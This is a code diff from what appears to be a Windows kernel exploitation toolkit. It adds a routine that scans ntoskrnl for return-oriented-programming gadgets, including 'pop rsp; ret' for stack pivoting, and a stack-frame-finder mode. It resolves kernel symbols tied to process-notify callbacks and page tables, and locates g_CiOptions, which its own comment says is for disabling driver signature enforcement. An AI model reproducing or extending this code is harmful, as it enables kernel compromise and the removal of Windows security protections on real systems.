@@ -22,11 +22,20 @@
         return false; \
     }
 
+#define GetGadget(query, target_var, needRet) \
+    { \
+        auto hits = FindGadgetByText(img, query, needRet); \
+        if (!hits.empty()) { \
+            target_var = hits[0]; \
+            printf("[+] Gadget ('%s') = 0x%llx\n", query, target_var); \
+        } else { \
+            printf("[!] Failed to find gadget: %s\n", query); \
+        } \
+    }
+
 
 bool Kit::initoffset(char option) {
-    printf("[*] Initializing Dynamic Offset Engine...\n");
-
-    if (option == 'r') {
+    if (option == 'r') { //rop finder
         printf("Initializating rop gadget finder...\n");
         if (offsets.GADGET_ret) {
             printf("already initialized.\n");
@@ -36,17 +45,9 @@ bool Kit::initoffset(char option) {
         ImageMapping img{};
         if (!MapImageFile(kDefaultNtosPath, img)) return false;
 
-        auto GetGadget = [&](const std::string& query, ULONG64& target, bool needRet) {
-            auto hits = FindGadgetByText(img, query, needRet);
-            if (!hits.empty()) {
-                target = hits[0]; // Grab the first valid hit
-                printf("[+] Gadget ('%s') = 0x%llx\n", query.c_str(), target);
-            }
-            };
-
-        GetGadget("pop rcx ; ret", offsets.GADGET_pop_rcx_ret, true);
-        GetGadget("pop rdx ; ret", offsets.GADGET_pop_rdx_ret, true);
-        GetGadget("pop rax ; ret", offsets.GADGET_pop_rax_ret, true);
+        GetGadget("pop rcx ; ret", offsets.GADGET_pop_rcx_ret, false);
+        GetGadget("pop rdx ; ret", offsets.GADGET_pop_rdx_ret, false);
+        GetGadget("pop rax ; ret", offsets.GADGET_pop_rax_ret, false);
         GetGadget("jmp rax", offsets.GADGET_jmp_rax, false);
         GetGadget("ret", offsets.GADGET_ret, false);
 
@@ -54,7 +55,24 @@ bool Kit::initoffset(char option) {
         return true;
     }
 
-    if (option == 'd') { //init cidll
+    if (option == 'f') { //call rax for frame finder
+        printf("Initializating (semi speedy) stack frame finder ...\n");
+        if (offsets.GADGET_pop_rsp_ret) {
+            printf("already initialized.\n");
+            return true;
+        }
+
+        ImageMapping img{};
+        if (!MapImageFile(kDefaultNtosPath, img)) return false;
+
+        GetGadget("jmp rax", offsets.GADGET_jmp_rax, false);
+        GetGadget("pop rsp; ret", offsets.GADGET_pop_rsp_ret, false);
+        UnmapImageFile(img);
+        return true;
+    }
+
+
+    if (option == 'd') { //init cidll for driver signing enforcement disabling
         if (offsets.g_CiOptions) {
             printf("DSE already initialized.\n");
             return true;
@@ -99,6 +117,8 @@ bool Kit::initoffset(char option) {
         return true;
     }
 
+    printf("[*] Initializing Dynamic Offset Engine...\n");
+
     ntstructs::NtoskrnlStructWalker w;
     w.Initialize();
 
@@ -131,6 +151,7 @@ bool Kit::initoffset(char option) {
     RESOLVE_SYM("PsSetCreateProcessNotifyRoutine", PsSetCreateProcessNotifyRoutine);
     RESOLVE_SYM("PsResumeProcess", PsResumeProcess);
     RESOLVE_SYM("ZwTerminateThread", ZwTerminateThreadOffset);
+    RESOLVE_SYM("ZwOpenFile", ZwOpenFile);
     RESOLVE_SYM("MiGetPteAddress", MiGetPteAddress);
     RESOLVE_SYM("PsLoadedModuleList", PsLoadedModuleList);
     RESOLVE_SYM("PspCreateProcessNotifyRoutine", PspCreateProcessNotifyRoutine);
@@ -149,7 +170,7 @@ bool Kit::initoffset(char option) {
             uint32_t sysno = *(uint32_t*)((uint8_t*)stub + 4);
             offsets.Syscall_NtSetQuotaInformationFile = sysno;
             printf("[+] NtSetQuotaInformationFile Syscall Index: 0x%x\n", sysno);
-        }
+        }  
     }
 
     // kernlbase 
